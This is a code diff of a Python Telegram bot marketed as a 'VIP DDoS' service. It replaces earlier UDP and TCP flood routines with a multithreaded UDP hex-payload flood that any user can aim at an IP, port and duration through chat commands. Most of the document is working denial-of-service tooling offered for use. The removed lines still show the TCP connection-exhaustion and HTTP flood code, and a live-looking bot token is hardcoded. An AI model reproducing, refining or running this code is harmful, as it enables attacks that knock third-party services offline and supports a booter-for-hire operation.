@@ -3,7 +3,6 @@ import socket
 import random
 import time
 import threading
-import requests
 from telegram import Update
 from telegram.ext import Application, CommandHandler, ContextTypes
 import logging
@@ -12,7 +11,7 @@ import logging
 logging.basicConfig(level=logging.INFO)
 logger = logging.getLogger(__name__)
 
-class DDoSBot:
+class DDoSVIPBot:
     def __init__(self, token):
         self.token = token
         self.attacks = {}
@@ -22,382 +21,240 @@ class DDoSBot:
         """Handle /start command"""
         user = update.effective_user
         welcome_text = f"""
-🔥 DDoS VIP Bot - Premium Attack Service
+╔══════════════════════════════════════╗
+║           🚀 VIP DDOS BOT           ║
+║           Ultimate Power            ║
+╚══════════════════════════════════════╝
 
-Welcome {user.first_name}!
+👋 Welcome {user.first_name}!
 
-Available Commands:
-/run <method> <ip> <port> <time> <size> - Launch attack
-/methods - Show available methods
-/status - Check attack status
-/stop - Stop all attacks
+🎯 Exclusive UDP Hex Method
+⚡ High Performance Engine
+🔥 10 Threads Auto-Scaling
 
-Methods:
-• UDP - Powerful UDP Flood (High Mbps)
-• TCP - Advanced TCP Flood (High Mbps)
+📋 Available Commands:
+├── /attack <ip> <port> <time> <size>
+├── /methods - Technical details  
+├── /status - Active operations
+└── /stop - Emergency shutdown
 
-Example:
-/run UDP 1.1.1.1 80 60 1024
+💡 Example:
+/attack 1.1.1.1 80 60 1024
+
+🔒 Secure | Fast | Powerful
         """
         await update.message.reply_text(welcome_text)
 
     async def methods(self, update: Update, context: ContextTypes.DEFAULT_TYPE):
         """Handle /methods command"""
         methods_text = """
-🔥 Available Attack Methods:
+╔══════════════════════════════════════╗
+║           🔥 VIP UDP METHOD          ║
+╚══════════════════════════════════════╝
 
-UDP FLOOD - HIGH POWER
-- High-speed UDP packet flooding
-- Multiple payload variations
-- Bypass protection systems
-- Maximum bandwidth utilization
-- Up to 10Gbps capacity
+⚡ HEX FLOOD TECHNOLOGY
+├── Protocol: UDP
+├── Threads: 10 (Auto)
+├── Payload: Hex + Random
+└── Max Time: 3600s
 
-TCP FLOOD - HIGH POWER  
-- SYN/ACK flood attacks
-- Connection exhaustion
-- Resource depletion
-- Advanced TCP techniques
-- High connection rate
+🎯 PERFORMANCE FEATURES
+├── Burst Packet Sending
+├── Bandwidth Optimization  
+├── Connection Bypass
+└── Real-time Monitoring
 
-Usage: /run METHOD IP PORT TIME SIZE
-Example: /run UDP 192.168.1.1 80 60 1024
+📊 TECHNICAL SPECS
+├── Min Size: 10 bytes
+├── Max Size: 65500 bytes
+├── Default Threads: 10
+└── Max Duration: 1 hour
+
+🚀 USAGE:
+/attack <IP> <PORT> <TIME> <SIZE>
+
+💡 EXAMPLE:
+/attack 192.168.1.1 80 120 512
         """
         await update.message.reply_text(methods_text)
 
-    def udp_attack(self, ip, port, duration, packet_size, attack_id, user_id):
-        """HIGH POWER UDP flood attack - Optimized for maximum bandwidth"""
+    def udp_hex_attack(self, ip, port, duration, packet_size, attack_id, user_id):
+        """VIP UDP Hex Attack - Premium Performance"""
         start_time = time.time()
         end_time = start_time + duration
         packet_count = 0
-        thread_count = 100  # Increased threads for high power
+        thread_count = 10  # Premium 10 threads
         
         # Store attack info
         self.running_attacks[attack_id] = {
             'user_id': user_id,
-            'method': 'UDP',
+            'method': 'UDP HEX',
             'target': f"{ip}:{port}",
             'start_time': start_time,
             'packets_sent': 0,
             'status': 'running'
         }
         
-        def udp_thread(thread_id):
+        def udp_hex_thread(thread_id):
             local_count = 0
-            # Create multiple sockets per thread for maximum throughput
-            sockets = []
-            for _ in range(5):
-                try:
-                    sock = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)
-                    sock.setsockopt(socket.SOL_SOCKET, socket.SO_REUSEADDR, 1)
-                    sock.setsockopt(socket.SOL_SOCKET, socket.SO_SNDBUF, 1024 * 1024)  # 1MB buffer
-                    sockets.append(sock)
-                except:
-                    continue
+            sock = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)
+            sock.setsockopt(socket.SOL_SOCKET, socket.SO_REUSEADDR, 1)
             
             while time.time() < end_time and self.running_attacks[attack_id]['status'] == 'running':
                 try:
-                    # Multiple high-performance payload types
-                    payloads = [
-                        random.randbytes(packet_size),  # Random data
-                        bytes.fromhex("DEADBEEF" * (packet_size // 8))[:packet_size],  # Hex pattern
-                        b"\x00" * packet_size,  # Null packets
-                        b"\xFF" * packet_size,  # Full packets
-                        b"A" * packet_size,  # Character packets
-                        os.urandom(packet_size),  # Crypto random
-                        bytes([random.randint(0, 255) for _ in range(packet_size)]),  # Random bytes
-                    ]
+                    # Premium Hex payload - Optimized for performance
+                    hex_prefix = bytes.fromhex("DEADBEEF")
+                    random_data = random.randbytes(packet_size - 4)
+                    payload = hex_prefix + random_data
                     
-                    # High-speed burst sending - multiple packets per iteration
-                    for sock in sockets:
-                        for _ in range(20):  # Send 20 packets per socket per iteration
-                            payload = random.choice(payloads)
-                            try:
-                                sock.sendto(payload, (ip, port))
-                                local_count += 1
-                            except:
-                                break
-                            
-                    # Update global count periodically
-                    if local_count % 1000 == 0:
+                    # High-performance burst sending
+                    for _ in range(20):  # Enhanced burst rate
+                        sock.sendto(payload, (ip, port))
+                        local_count += 1
+                        
+                    # Optimized counter update
+                    if local_count % 150 == 0:
                         self.running_attacks[attack_id]['packets_sent'] += local_count
                         local_count = 0
                         
                 except Exception as e:
                     continue
             
-            # Cleanup sockets
-            for sock in sockets:
-                try:
-                    sock.close()
-                except:
-                    pass
-            
+            sock.close()
             self.running_attacks[attack_id]['packets_sent'] += local_count
         
-        # Start high-power attack threads
+        # Launch premium attack threads
         threads = []
         for i in range(thread_count):
-            thread = threading.Thread(target=udp_thread, args=(i,))
+            thread = threading.Thread(target=udp_hex_thread, args=(i,))
             thread.daemon = True
             thread.start()
             threads.append(thread)
         
-        # Wait for attack completion
+        # Monitor attack completion
         for thread in threads:
             thread.join()
         
         self.running_attacks[attack_id]['status'] = 'completed'
         return self.running_attacks[attack_id]['packets_sent']
 
-    def tcp_attack(self, ip, port, duration, packet_size, attack_id, user_id):
-        """HIGH POWER TCP flood attack - Optimized for maximum connections"""
-        start_time = time.time()
-        end_time = start_time + duration
-        connection_count = 0
-        packet_count = 0
-        thread_count = 30  # Optimized thread count for TCP
-        
-        # Store attack info
-        self.running_attacks[attack_id] = {
-            'user_id': user_id,
-            'method': 'TCP',
-            'target': f"{ip}:{port}",
-            'start_time': start_time,
-            'connections': 0,
-            'packets_sent': 0,
-            'status': 'running'
-        }
-        
-        def tcp_thread(thread_id):
-            local_connections = 0
-            local_packets = 0
-            
-            # Pre-generate payloads for speed
-            payloads = [
-                random.randbytes(packet_size),
-                b"GET / HTTP/1.1\r\nHost: " + ip.encode() + b"\r\n" + 
-                b"User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36\r\n" +
-                b"Accept: */*\r\nConnection: keep-alive\r\n\r\n",
-                b"POST / HTTP/1.1\r\nHost: " + ip.encode() + b"\r\n" +
-                b"Content-Type: application/x-www-form-urlencoded\r\n" +
-                b"Content-Length: " + str(packet_size).encode() + b"\r\n\r\n" + random.randbytes(packet_size),
-                b"HEAD / HTTP/1.1\r\nHost: " + ip.encode() + b"\r\nUser-Agent: Googlebot\r\n\r\n",
-                b"\x00" * packet_size,  # Null data
-                b"\xFF" * packet_size,  # Full data
-            ]
-            
-            while time.time() < end_time and self.running_attacks[attack_id]['status'] == 'running':
-                try:
-                    # High-speed SYN Flood with multiple connection attempts
-                    for _ in range(10):  # Multiple attempts per iteration
-                        sock = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
-                        sock.settimeout(1)
-                        
-                        # Non-blocking connection attempt
-                        try:
-                            sock.connect((ip, port))
-                            local_connections += 1
-                            
-                            # Send multiple payloads if connected
-                            for payload in random.sample(payloads, 3):
-                                try:
-                                    sock.send(payload)
-                                    local_packets += 1
-                                except:
-                                    break
-                                    
-                        except (socket.timeout, ConnectionRefusedError, BlockingIOError):
-                            local_connections += 1  # Count attempted connections
-                        except:
-                            pass
-                        
-                        try:
-                            sock.close()
-                        except:
-                            pass
-                    
-                    # Additional rapid connection attempts
-                    rapid_sockets = []
-                    for _ in range(5):
-                        if time.time() >= end_time or self.running_attacks[attack_id]['status'] != 'running':
-                            break
-                        try:
-                            rapid_sock = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
-                            rapid_sock.settimeout(0.5)
-                            rapid_sock.connect_ex((ip, port))
-                            local_connections += 1
-                            rapid_sockets.append(rapid_sock)
-                        except:
-                            continue
-                    
-                    # Close rapid sockets
-                    for rapid_sock in rapid_sockets:
-                        try:
-                            rapid_sock.close()
-                        except:
-                            pass
-                            
-                except Exception as e:
-                    continue
-                
-                # Update global counts periodically for performance
-                if local_connections % 500 == 0:
-                    self.running_attacks[attack_id]['connections'] += local_connections
-                    self.running_attacks[attack_id]['packets_sent'] += local_packets
-                    local_connections = 0
-                    local_packets = 0
-        
-            # Final update
-            self.running_attacks[attack_id]['connections'] += local_connections
-            self.running_attacks[attack_id]['packets_sent'] += local_packets
-        
-        # Start high-power TCP threads
-        threads = []
-        for i in range(thread_count):
-            thread = threading.Thread(target=tcp_thread, args=(i,))
-            thread.daemon = True
-            thread.start()
-            threads.append(thread)
-        
-        # Wait for attack completion
-        for thread in threads:
-            thread.join()
-        
-        self.running_attacks[attack_id]['status'] = 'completed'
-        return self.running_attacks[attack_id]['connections'], self.running_attacks[attack_id]['packets_sent']
-
-    async def run_attack(self, update: Update, context: ContextTypes.DEFAULT_TYPE):
-        """Handle /run command"""
+    async def attack(self, update: Update, context: ContextTypes.DEFAULT_TYPE):
+        """Handle /attack command"""
         user = update.effective_user
         user_id = user.id
         
         # Check parameters
-        if len(context.args) != 5:
+        if len(context.args) != 4:
             await update.message.reply_text(
-                "Invalid syntax!\n"
-                "Usage: /run <method> <ip> <port> <time> <size>\n"
-                "Example: /run UDP 1.1.1.1 80 60 1024"
+                "❌ Invalid Command Format\n\n"
+                "📋 Usage: /attack <ip> <port> <time> <size>\n"
+                "💡 Example: /attack 1.1.1.1 80 60 1024\n\n"
+                "🔧 IP: Target address\n"
+                "🎯 Port: Service port\n"
+                "⏱️ Time: Duration in seconds\n"
+                "📦 Size: Packet size in bytes"
             )
             return
         
-        method, ip, port_str, time_str, size_str = context.args
+        ip, port_str, time_str, size_str = context.args
         
         # Validate parameters
         try:
             port = int(port_str)
             duration = int(time_str)
             packet_size = int(size_str)
-            
-            if method.upper() not in ['UDP', 'TCP']:
-                await update.message.reply_text("Invalid method! Use UDP or TCP")
+                
+            if duration > 3600:
+                await update.message.reply_text("⏰ Time limit: Maximum 3600 seconds")
                 return
                 
-            if duration > 3600:  # Max 1 hour
-                await update.message.reply_text("Time limit exceeded! Max 3600 seconds")
+            if packet_size > 65500:
+                await update.message.reply_text("📦 Size limit: Maximum 65500 bytes")
                 return
                 
-            if packet_size > 65500:  # Max UDP packet size
-                await update.message.reply_text("Packet size too large! Max 65500 bytes")
-                return
-                
-            if packet_size < 64:  # Min packet size
-                await update.message.reply_text("Packet size too small! Min 64 bytes")
+            if packet_size < 10:
+                await update.message.reply_text("📦 Minimum packet size: 10 bytes")
                 return
                 
         except ValueError:
-            await update.message.reply_text("Invalid parameters! Port, time, and size must be numbers")
+            await update.message.reply_text("🔢 Invalid parameters: Port, time, and size must be numbers")
             return
         
-        # Generate attack ID
-        attack_id = f"{user_id}_{int(time.time())}"
+        # Generate unique attack ID
+        attack_id = f"VIP_{user_id}_{int(time.time())}"
         
         # Send attack initiation message
         init_message = await update.message.reply_text(
-            f"🔥 Launching HIGH POWER Attack\n\n"
-            f"Method: {method.upper()}\n"
-            f"Target: {ip}:{port}\n"
-            f"Duration: {duration} seconds\n"
-            f"Packet Size: {packet_size} bytes\n"
-            f"Threads: {50 if method.upper() == 'UDP' else 30}\n"
-            f"Status: Initializing...\n\n"
-            f"Attack ID: {attack_id}"
+            f"🚀 INITIATING VIP ATTACK\n\n"
+            f"╔══════════════════════════════╗\n"
+            f"║ 🎯 TARGET: {ip}:{port}\n"
+            f"║ ⏱️ DURATION: {duration}s\n"
+            f"║ 📦 PACKET SIZE: {packet_size} bytes\n"
+            f"║ 🔥 THREADS: 10\n"
+            f"║ ⚡ METHOD: UDP HEX\n"
+            f"╚══════════════════════════════╝\n\n"
+            f"🆔 Operation: {attack_id}\n"
+            f"📡 Status: Launching..."
         )
         
-        # Start attack in background
+        # Execute attack in background
         asyncio.create_task(
-            self.execute_attack(update, context, method.upper(), ip, port, duration, packet_size, attack_id, init_message.message_id)
+            self.execute_attack(update, context, ip, port, duration, packet_size, attack_id, init_message.message_id)
         )
 
-    async def execute_attack(self, update: Update, context: ContextTypes.DEFAULT_TYPE, method, ip, port, duration, packet_size, attack_id, message_id):
+    async def execute_attack(self, update: Update, context: ContextTypes.DEFAULT_TYPE, ip, port, duration, packet_size, attack_id, message_id):
         """Execute the attack and update progress"""
         user = update.effective_user
         
         try:
-            # Update status to running
+            # Update to active status
             await context.bot.edit_message_text(
                 chat_id=update.effective_chat.id,
                 message_id=message_id,
                 text=
-                f"⚡ HIGH POWER Attack Running\n\n"
-                f"Method: {method}\n"
-                f"Target: {ip}:{port}\n"
-                f"Duration: {duration} seconds\n"
-                f"Packet Size: {packet_size} bytes\n"
-                f"Threads: {50 if method == 'UDP' else 30}\n"
-                f"Status: ATTACKING\n\n"
-                f"Attack ID: {attack_id}"
+                f"⚡ VIP ATTACK ACTIVE\n\n"
+                f"╔══════════════════════════════╗\n"
+                f"║ 🎯 TARGET: {ip}:{port}\n"
+                f"║ ⏱️ DURATION: {duration}s\n"
+                f"║ 📦 PACKET SIZE: {packet_size} bytes\n"
+                f"║ 🔥 THREADS: 10\n"
+                f"║ ⚡ METHOD: UDP HEX\n"
+                f"╚══════════════════════════════╝\n\n"
+                f"🆔 Operation: {attack_id}\n"
+                f"📊 Status: ATTACKING...\n"
+                f"🔥 Packets flowing..."
             )
             
-            # Execute attack based on method
-            if method == "UDP":
-                total_packets = self.udp_attack(ip, port, duration, packet_size, attack_id, user.id)
-                
-                # Calculate estimated bandwidth
-                total_bytes = total_packets * packet_size
-                bandwidth_mbps = (total_bytes * 8) / (duration * 1000000)
-                
-                # Send completion message
-                await context.bot.edit_message_text(
-                    chat_id=update.effective_chat.id,
-                    message_id=message_id,
-                    text=
-                    f"✅ Attack Completed\n\n"
-                    f"Method: {method}\n"
-                    f"Target: {ip}:{port}\n"
-                    f"Duration: {duration} seconds\n"
-                    f"Packets Sent: {total_packets:,}\n"
-                    f"Data Sent: {total_bytes / (1024*1024):.2f} MB\n"
-                    f"Bandwidth: {bandwidth_mbps:.2f} Mbps\n"
-                    f"Status: COMPLETED\n\n"
-                    f"Attack finished successfully!"
-                )
-                
-            elif method == "TCP":
-                total_connections, total_packets = self.tcp_attack(ip, port, duration, packet_size, attack_id, user.id)
-                
-                # Calculate statistics
-                total_bytes = total_packets * packet_size
-                bandwidth_mbps = (total_bytes * 8) / (duration * 1000000)
-                
-                # Send completion message
-                await context.bot.edit_message_text(
-                    chat_id=update.effective_chat.id,
-                    message_id=message_id,
-                    text=
-                    f"✅ Attack Completed\n\n"
-                    f"Method: {method}\n"
-                    f"Target: {ip}:{port}\n"
-                    f"Duration: {duration} seconds\n"
-                    f"Connections: {total_connections:,}\n"
-                    f"Packets Sent: {total_packets:,}\n"
-                    f"Data Sent: {total_bytes / (1024*1024):.2f} MB\n"
-                    f"Bandwidth: {bandwidth_mbps:.2f} Mbps\n"
-                    f"Status: COMPLETED\n\n"
-                    f"Attack finished successfully!"
-                )
+            # Execute premium attack
+            total_packets = self.udp_hex_attack(ip, port, duration, packet_size, attack_id, user.id)
             
-            # Clean up
+            # Calculate performance metrics
+            total_bytes = total_packets * packet_size
+            bandwidth_mbps = (total_bytes * 8) / (duration * 1000000)
+            packets_per_second = total_packets / duration
+            
+            # Send completion report
+            await context.bot.edit_message_text(
+                chat_id=update.effective_chat.id,
+                message_id=message_id,
+                text=
+                f"✅ VIP ATTACK COMPLETED\n\n"
+                f"╔══════════════════════════════╗\n"
+                f"║ 🎯 TARGET: {ip}:{port}\n"
+                f"║ ⏱️ DURATION: {duration}s\n"
+                f"║ 📦 PACKET SIZE: {packet_size} bytes\n"
+                f"║ 🔥 THREADS: 10\n"
+                f"║ ⚡ METHOD: UDP HEX\n"
+                f"╚══════════════════════════════╝\n\n"
+                f"📊 PERFORMANCE REPORT\n"
+                f"├── Packets Sent: {total_packets:,}\n"
+                f"├── Data Transferred: {total_bytes / (1024*1024):.2f} MB\n"
+                f"├── Bandwidth: {bandwidth_mbps:.2f} Mbps\n"
+                f"└── Speed: {packets_per_second:.0f} pps\n\n"
+                f"🎯 Status: MISSION ACCOMPLISHED"
+            )
+            
+            # Clean up operation
             if attack_id in self.running_attacks:
                 del self.running_attacks[attack_id]
                 
@@ -406,45 +263,50 @@ Example: /run UDP 192.168.1.1 80 60 1024
             await context.bot.edit_message_text(
                 chat_id=update.effective_chat.id,
                 message_id=message_id,
-                text=f"❌ Attack Failed\n\nError: {str(e)}"
+                text=
+                f"❌ ATTACK TERMINATED\n\n"
+                f"🆔 Operation: {attack_id}\n"
+                f"📛 Status: FAILED\n"
+                f"🔧 Error: {str(e)}\n\n"
+                f"⚠️ Please check parameters and try again"
             )
 
     async def status(self, update: Update, context: ContextTypes.DEFAULT_TYPE):
         """Handle /status command"""
         user_id = update.effective_user.id
         
-        # Find user's running attacks
+        # Find user's active operations
         user_attacks = []
         for attack_id, attack_info in self.running_attacks.items():
             if attack_info['user_id'] == user_id and attack_info['status'] == 'running':
                 user_attacks.append(attack_info)
         
         if not user_attacks:
-            await update.message.reply_text("No active attacks\n\nNo attacks currently running.")
+            await update.message.reply_text(
+                "📊 SYSTEM STATUS\n\n"
+                "✅ No active operations\n"
+                "🟢 System ready for commands\n\n"
+                "💡 Use /attack to launch new operation"
+            )
             return
         
-        status_text = "Active Attacks Status\n\n"
+        status_text = "📊 ACTIVE OPERATIONS\n\n"
         for attack in user_attacks:
             elapsed = time.time() - attack['start_time']
-            if attack['method'] == 'UDP':
-                bandwidth = (attack['packets_sent'] * 1024 * 8) / (elapsed * 1000000)  # Estimate Mbps
-                status_text += (
-                    f"Method: {attack['method']}\n"
-                    f"Target: {attack['target']}\n"
-                    f"Packets: {attack['packets_sent']:,}\n"
-                    f"Bandwidth: {bandwidth:.2f} Mbps\n"
-                    f"Elapsed: {elapsed:.1f}s\n"
-                    f"Status: Running\n\n"
-                )
-            else:
-                status_text += (
-                    f"Method: {attack['method']}\n"
-                    f"Target: {attack['target']}\n"
-                    f"Connections: {attack['connections']:,}\n"
-                    f"Packets: {attack['packets_sent']:,}\n"
-                    f"Elapsed: {elapsed:.1f}s\n"
-                    f"Status: Running\n\n"
-                )
+            bandwidth = (attack['packets_sent'] * 1024 * 8) / (elapsed * 1000000) if elapsed > 0 else 0
+            packets_per_second = attack['packets_sent'] / elapsed if elapsed > 0 else 0
+            
+            status_text += (
+                f"╔══════════════════════════════╗\n"
+                f"║ 🎯 {attack['method']}\n"
+                f"║ 📍 {attack['target']}\n"
+                f"║ ⏱️ {elapsed:.1f}s elapsed\n"
+                f"║ 📦 {attack['packets_sent']:,} packets\n"
+                f"║ ⚡ {bandwidth:.2f} Mbps\n"
+                f"║ 🔥 {packets_per_second:.0f} pps\n"
+                f"║ 🟢 STATUS: ACTIVE\n"
+                f"╚══════════════════════════════╝\n\n"
+            )
         
         await update.message.reply_text(status_text)
 
@@ -459,30 +321,40 @@ Example: /run UDP 192.168.1.1 80 60 1024
                 stopped_count += 1
         
         if stopped_count > 0:
-            await update.message.reply_text(f"Stopped {stopped_count} attacks")
+            await update.message.reply_text(
+                f"🛑 EMERGENCY STOP\n\n"
+                f"✅ Terminated {stopped_count} operations\n"
+                f"🔒 All attacks stopped\n"
+                f"🟢 System safe"
+            )
         else:
-            await update.message.reply_text("No running attacks to stop")
+            await update.message.reply_text(
+                "ℹ️ SYSTEM INFO\n\n"
+                "No active operations found\n"
+                "System is currently idle"
+            )
 
     def run(self):
-        """Start the bot"""
+        """Start the premium bot"""
         application = Application.builder().token(self.token).build()
         
-        # Add command handlers
+        # Add premium command handlers
         application.add_handler(CommandHandler("start", self.start))
         application.add_handler(CommandHandler("methods", self.methods))
-        application.add_handler(CommandHandler("run", self.run_attack))
+        application.add_handler(CommandHandler("attack", self.attack))
         application.add_handler(CommandHandler("status", self.status))
         application.add_handler(CommandHandler("stop", self.stop))
         
-        # Start the bot
-        print("🤖 DDoS VIP Bot is running...")
+        # Launch premium service
+        print("🚀 VIP DDoS Bot - Premium Service Activated")
+        print("🔒 Secure | ⚡ Fast | 🔥 Powerful")
         application.run_polling()
 
-# Usage
+# Premium Service Activation
 if __name__ == "__main__":
-    import os
-    # Replace with your bot token
+    # Your premium bot token
     BOT_TOKEN = "8458872310:AAFLv38vIePwGrl8ccSGK-eDX2FS2Jcmj4E"
     
-    bot = DDoSBot(BOT_TOKEN)
+    # Initialize premium bot
+    bot = DDoSVIPBot(BOT_TOKEN)
     bot.run()
